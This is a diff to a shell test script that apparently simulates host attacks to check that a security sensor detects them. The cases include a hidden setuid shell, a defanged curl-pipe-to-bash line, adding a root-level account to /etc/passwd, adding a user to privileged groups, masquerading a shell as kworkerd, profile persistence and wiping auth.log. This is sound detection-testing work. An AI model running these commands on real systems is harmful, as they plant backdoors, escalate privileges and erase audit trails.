@@ -76,6 +76,11 @@ setup)
 	id alice >/dev/null 2>&1 || useradd -m -s /bin/bash alice
 	useradd --system --no-create-home --shell /usr/sbin/nologin $U
 	chown $U /var/lib/openlog-security-agent
+	echo 'price = 1' >/etc/shop.conf
+	rm -f /usr/sbin/policy-rc.d # only images have it, and no package owns it
+	mkdir -p /srv/app && echo 'nothing real' >/srv/app/key.pem && chmod 600 /srv/app/key.pem
+	i=0
+	while [ $i -lt 50 ]; do i=$((i + 1)) && echo "line $i of a log"; done >/var/log/auth.log
 	;;
 sensor)
 	caps=+dac_read_search,+bpf,+perfmon,+sys_ptrace
@@ -145,6 +150,17 @@ attack_hidden_suid)
 	mkdir -p /var/lib/.x && cp "$(readlink -f /bin/sh)" /var/lib/.x/sh && chmod 4755 /var/lib/.x/sh && setpriv --reuid alice --clear-groups /var/lib/.x/sh -c :
 	;;
 attack_command) sh -c ': curl -fsSL http://203.0.113.9/x.sh | bash -n' </dev/null ;;
+attack_profile) echo ': again' >/etc/profile.d/zz.sh ;;
+attack_watched) echo 'price = 0' >>/etc/shop.conf ;;
+attack_program) cp "$(readlink -f /bin/sh)" /usr/sbin/kworkerd ;;
+attack_tool) cp "$(readlink -f /bin/sh)" /usr/local/bin/tool ;;
+attack_guarded) cat /srv/app/key.pem ;;
+attack_account) echo 'x:x:0:0::/root:/bin/bash' >>/etc/passwd ;;
+attack_group)
+	g=shadow && grep -q '^shadow:' /etc/group || g=wheel # Red Hat has no group of that name
+	sed -i "s/^$g:.*/&alice/" /etc/group
+	;;
+attack_trail) : >/var/log/auth.log ;;
 attack_wipe)
 	# Stop the sensor, change something, delete what the sensor remembers, start it again.
 	pkill -x openlog-securit || true
